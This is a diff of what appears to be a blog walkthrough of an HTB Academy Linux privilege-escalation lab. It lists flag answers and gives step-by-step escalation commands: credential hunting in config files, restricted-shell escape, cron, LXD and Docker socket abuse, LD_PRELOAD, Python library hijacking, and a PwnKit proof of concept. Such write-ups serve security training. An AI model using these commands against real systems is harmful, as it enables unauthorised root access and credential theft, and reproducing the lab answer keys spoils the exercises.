@@ -59,18 +59,23 @@ This module delivers a battle-tested playbook for Linux local privilege escalati
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-grep -r 'HTB{' / 2>/dev/null
+grep -r 'HTB{' / 2>/dev/null (-r: research recursively)
 ```
-(-r: research recursively)
 
 Linux Services & Internals Enumeration
-Question: What is the latest Python version that is installed on the target?
-Answer: 3.11
+> **Lab Question**: What is the latest Python version that is installed on the target?
+>
+> **Flag / Answer**: `3.11`
+{: .prompt-info }
+
 Command: apt list --installed | grep python
 
 Credential Hunting
-Question: Find the WordPress database password.
-Answer: W0rdpr3ss_sekur1ty!
+> **Lab Question**: Find the WordPress database password.
+>
+> **Flag / Answer**: `W0rdpr3ss_sekur1ty!`
+{: .prompt-info }
+
 Command: find / -type f -name 'wp-config.php' -exec grep -E
 'DB_USER|DB_PASSWORD' {} + 2>/dev/null
 
@@ -89,9 +94,11 @@ echo $PATH | awk -F':' '{print $NF}'
 ```
 
 Escaping Restricted Shells:
-Question: Use different approaches to escape the restricted shell and read the
-flag.txt file. Submit the contents as the answer .
-Answer: HTB{35c4p3_7h3_r3stricted_5h311}
+> **Lab Question**: Use different approaches to escape the restricted shell and read the flag.txt file. Submit the contents as the answer .
+>
+> **Flag / Answer**: `HTB{35c4p3_7h3_r3stricted_5h311}`
+{: .prompt-info }
+
 Command: echo "$(<flag.txt )"
 (the purpose is to use echo which is available in this restricted shell to replace
 ```bash
@@ -113,22 +120,30 @@ called current.txt.
 Step 2. Run 'find / -user root -perm -4000 -exec ls -ldb {} \; 2>/dev/null | grep -
 vF -f <(awk '{print $9}' current.txt) | awk '{print $9}''
 
-Question: Find a file with the setuid bit set that was not shown in the section
-command output (full path to the binary).
-Answer: /usr/bin/facter
+> **Lab Question**: Find a file with the setuid bit set that was not shown in the section command output (full path to the binary).
+>
+> **Flag / Answer**: `/usr/bin/facter`
+{: .prompt-info }
+
 Command: find / -user root -perm -6000 -exec ls -ldb {} \; 2>/dev/null
 This time as there was single option on original output, so take the other one.
 
 ```bash
 Sudo Rights Abuse:
 ```
-Question: What command can the htb-student user run as root?
-Answer: /usr/bin/openssl
+> **Lab Question**: What command can the htb-student user run as root?
+>
+> **Flag / Answer**: `/usr/bin/openssl`
+{: .prompt-info }
+
 Command: sudo -l
 
 Privileged Groups:
-Question: Use the privileged group rights of the secaudit user to locate a flag
-Answer: ch3ck_th0se_gr0uP_m3mb3erSh1Ps!
+> **Lab Question**: Use the privileged group rights of the secaudit user to locate a flag
+>
+> **Flag / Answer**: `ch3ck_th0se_gr0uP_m3mb3erSh1Ps!`
+{: .prompt-info }
+
 Command: 1. 'id' to see what groups the user is member of.
 2. observe the user is in group 'adm' that can access to /var/log.
 3. run 'find /var/log -type f 2>/dev/null -exec grep "flag" {} \;'
@@ -159,10 +174,11 @@ Step 4: obtain the flag with 'cat /root/screen_exploit/flag.txt'
 Link to the script can be found here.
 
 Cron Job Abuse:
-Question: Connect to the target system and escalate privileges by abusing the
-misconfigured cron job. Submit the contents of the flag.txt file in the
-/root/cron_abuse directory.
-Answer: 14347a2c977eb84508d3d50691a7ac4b
+> **Lab Question**: Connect to the target system and escalate privileges by abusing the misconfigured cron job. Submit the contents of the flag.txt file in the /root/cron_abuse directory.
+>
+> **Flag / Answer**: `14347a2c977eb84508d3d50691a7ac4b`
+{: .prompt-info }
+
 Command: Step 1: search for writeable files for 'others' group with the
 command: 'find / -path /proc -prune -o -type f -perm -o+w 2>/dev/null'
 Step 2: observe on result the file '/dmz-backups/backup.sh' . when we look at
@@ -189,7 +205,7 @@ Step 1: check the user is on either 'lxc' or 'lxd' with 'id' command.
 Step 2: go to container Image directory, then run: 'lxc image import
 image_name.tar .gz --alias ubuntutemp' to import the image
 Step 3: confirm image imported with 'lxc image list'
-Step 4: initialize the container with the image with elevated privilges the
+Step 4: initialize the container with the image with elevated privileges the
 command: 'lxc init ubuntutemp privesc -c security.privileged=true'.
 Step 5: add the device with the command 'lxc config device add privesc host-
 root disk source=/ path=/mnt/root recursive=true'
@@ -199,9 +215,11 @@ Step 8: after confirming the user is root within the shell with 'whoami' , run
 'find / -type f -name flag.txt 2>/dev/null -exec cat {} \;' to extract the flag.
 
 Docker:
-Question: Escalate the privileges on the target and obtain the flag.txt in the
-root directory. Submit the contents as the answer .
-Answer: HTB{D0ck3r_Pr1vE5c}
+> **Lab Question**: Escalate the privileges on the target and obtain the flag.txt in the root directory. Submit the contents as the answer .
+>
+> **Flag / Answer**: `HTB{D0ck3r_Pr1vE5c}`
+{: .prompt-info }
+
 Command: Step 1: run 'docker image ls' to observer existing docker images.
 Step 2: run 'docker -H unix:///var/run/docker.sock run -v /:/mnt --rm -it ubuntu
 chroot /mnt bash' – this will start new container based on 'ubuntu' image, it
@@ -239,9 +257,11 @@ Step 6: the refreshing will make the payload to be written and the root shell to
 be opened on terminal 2, then we cat the flag from /root/flag.txt.
 
 Miscellaneous Techniques:
-Question: Review the NFS server's export list and find a directory holding a
-flag.
-Answer: fc8c065b9384beaa162afe436a694acf
+> **Lab Question**: Review the NFS server's export list and find a directory holding a flag.
+>
+> **Flag / Answer**: `fc8c065b9384beaa162afe436a694acf`
+{: .prompt-info }
+
 Command: Step 1: on pwnbox machine run 'showmount -e &lt;target ip>'.
 Step 2: inspect the paths displayed on target machine with 'ls' and 'cat'.
 
@@ -268,9 +288,11 @@ Step 4: run it with './kernel_exploit' and get root shell.
 ```
 
 Shared Libraries:
-Question: Escalate privileges using LD_PRELOAD technique. Submit the
-contents of the flag.txt file in the /root/ld_preload directory.
-Answer: 6a9c151a599135618b8f09adc78ab5f1
+> **Lab Question**: Escalate privileges using LD_PRELOAD technique. Submit the contents of the flag.txt file in the /root/ld_preload directory.
+>
+> **Flag / Answer**: `6a9c151a599135618b8f09adc78ab5f1`
+{: .prompt-info }
+
 Command: step 1: run 'sudo -l' to see what binaries you as user can run with
 ```bash
 sudo (In challenge case is /usr/bin/openssl)
@@ -294,17 +316,20 @@ Step 6: now we have root shell and we can extract the flag.
 
 #### Technical Methodology & Exploit Execution:
 
-ldd --version
-
 ```bash
-Python Library Hijacking:
-Questions: Follow along with the examples in this section to escalate
+ldd --version
 ```
-privileges. Try to practice hijacking python libraries through the various
-methods discussed. Submit the contents of flag.txt under the root user as the
-answer .
-Answer: HTB{3xpl0i7iNG_Py7h0n_lI8R4ry_HIjiNX}
-Command: step 1: run 'sudo -l' to see what binaries we can run with sudo, we
+
+### Python Library Hijacking
+
+> **Lab Question**: Follow along with the examples in this section to escalate privileges. Try to practice hijacking python libraries through the various methods discussed. Submit the contents of flag.txt under the root user as the answer.
+>
+> **Flag / Answer**: `HTB{3xpl0i7iNG_Py7h0n_lI8R4ry_HIjiNX}`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+Step 1: run 'sudo -l' to see what binaries we can run with sudo, we
 can observer we can run '/usr/bin/python3' and '/home/htb-
 student/mem_status.py'.
 Step 2: run 'cat /home/htb-student/mem_status.py' – it's a simple script that
@@ -320,7 +345,7 @@ Step 5: vim the file, search for 'virtual_memory' (with typing /virtual_memory,
 then press Enter, then press 'n' to skip forward to next occurrence until we find
 
 ![Figure 9.1 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/linux-privilege-escalation/p009_01.jpg)
-*_Figure 9.1 — Lab execution and output verification (Page 9)_*
+*Figure 9.1 — Lab execution and output verification (Page 9)*
 
 
 ### Recent 0-Days
@@ -342,9 +367,11 @@ Step 3: on ncdu window – press 'b' to open shell (root shell).
 Step 4: cat the flag.
 
 Polkit:
-Question: Escalate the privileges and submit the contents of flag.txt as the
-answer .
-Answer: HTB{p0Lk1tt3n}
+> **Lab Question**: Escalate the privileges and submit the contents of flag.txt as the answer .
+>
+> **Flag / Answer**: `HTB{p0Lk1tt3n}`
+{: .prompt-info }
+
 Command: Step 1: download the exploit code from here.
 Step 2: compile the c code with 'gcc cve-2021-4034-poc.c -o poc'
 Step 3: run './poc' to gain root shell.
@@ -370,8 +397,11 @@ More details about the exploits are in here. Works on kernel 5.8-5.17.
 
 Final Test – Skill assessment:
 Linux Local Privilege Escalation - Skills Assessment:
-Question: Submit the contents of flag1.txt
-Answer: LLPE{d0n_ov3rl00k_h1dden_f1les!}
+> **Lab Question**: Submit the contents of flag1.txt
+>
+> **Flag / Answer**: `LLPE{d0n_ov3rl00k_h1dden_f1les!}`
+{: .prompt-info }
+
 Command: 'cat .config/.flag1.txt' (hidden file)
 
 
@@ -398,10 +428,10 @@ works.
 Step 5: cat the flag from '/home/barry/flag2.txt'.
 
 ![Figure 12.1 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/linux-privilege-escalation/p012_01.jpg)
-*_Figure 12.1 — Lab execution and output verification (Page 12)_*
+*Figure 12.1 — Lab execution and output verification (Page 12)*
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/linux-privilege-escalation/p012_02.jpg)
-*_Figure 12.2 — Lab execution and output verification (Page 12)_*
+*Figure 12.2 — Lab execution and output verification (Page 12)*
 
 
 > **Lab Question (Page 13)**: Submit the contents of flag3.txt
@@ -425,7 +455,7 @@ Barry is indeed member of the required adm group, so we can cat the flag.
 Step 3: cat the flag with cat /var/log/flag3.txt from barry user.
 
 ![Figure 13.1 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/linux-privilege-escalation/p013_01.jpg)
-*_Figure 13.1 — Lab execution and output verification (Page 13)_*
+*Figure 13.1 — Lab execution and output verification (Page 13)*
 
 
 > **Lab Question (Page 14)**: Submit the contents of flag4.txt
@@ -441,7 +471,7 @@ the user 'tomcat' may read the file. There are no group or other permissions.
 Step 2: the location of the file implies it is within the directory of 'tomcat 9'
 service, which according to 'nmap -sV'  check – running on port 8080:
 So I open the browser and open the website hosted on the target machine on
-the port, and see where users cradentials are stored:
+the port, and see where users credentials are stored:
 
 Step 3: run 'cat' on path will get permission deny, however 'ls -l' the directory
 which contains the file reveals it has a .bak (backup) file with read permissions:
@@ -449,7 +479,7 @@ which contains the file reveals it has a .bak (backup) file with read permission
 Step 4: cat that file:
 
 And we have username and password of admin of the service
-*Alternative approach to obtain the cradentials is to search throughout the
+*Alternative approach to obtain the credentials is to search throughout the
 machine with the command: 'find / -type f \( -name "*.conf" -o -name "*.bak" -
 o -name "*.config" -o -name "*.xml" -o -name "config*" \) -exec grep -H -i
 'password' {} \; 2>/dev/null | grep tomcat9'. It scans for passwords that contain
@@ -461,13 +491,13 @@ Following the instructions will obtain us a shell of tomcat9, exploiting
 vulnerability within tomcat9 service.
 
 ![Figure 14.1 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/linux-privilege-escalation/p014_01.jpg)
-*_Figure 14.1 — Lab execution and output verification (Page 14)_*
+*Figure 14.1 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.2 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/linux-privilege-escalation/p014_02.jpg)
-*_Figure 14.2 — Lab execution and output verification (Page 14)_*
+*Figure 14.2 — Lab execution and output verification (Page 14)*
 
 ![Figure 14.3 — Lab execution and output verification (Page 14)](/assets/images/posts/htb-academy/linux-privilege-escalation/p014_03.jpg)
-*_Figure 14.3 — Lab execution and output verification (Page 14)_*
+*Figure 14.3 — Lab execution and output verification (Page 14)*
 
 
 > **Lab Question (Page 15)**: Submit the contents of flag5.txt
@@ -483,10 +513,7 @@ results, implying the flag is located under root privileged directory. So we wil
 require root privileges to access to those.
 Step 2: on tomcat's user – run 'python3 -c 'import pty; pty.spawn("/bin/bash")''
 To get proper bash shell.
-Step 3: run 'sudo -l' to see sudo permissions of tomcat. We will find he has
-```bash
-sudo permissions for '/usr/bin/busctl':
-```
+Step 3: run 'sudo -l' to see sudo permissions of tomcat. We will find he has sudo permissions for '/usr/bin/busctl':
 
 Step 4: we can exploit the busctl to gain root shell:
 ```bash
@@ -498,7 +525,7 @@ Step 5: find where the flag is located with 'find / -type f -name "flag5.txt"
 Step 6: cat the flag.
 
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/linux-privilege-escalation/p015_01.jpg)
-*_Figure 15.1 — Lab execution and output verification (Page 15)_*
+*Figure 15.1 — Lab execution and output verification (Page 15)*
 
 
 ---
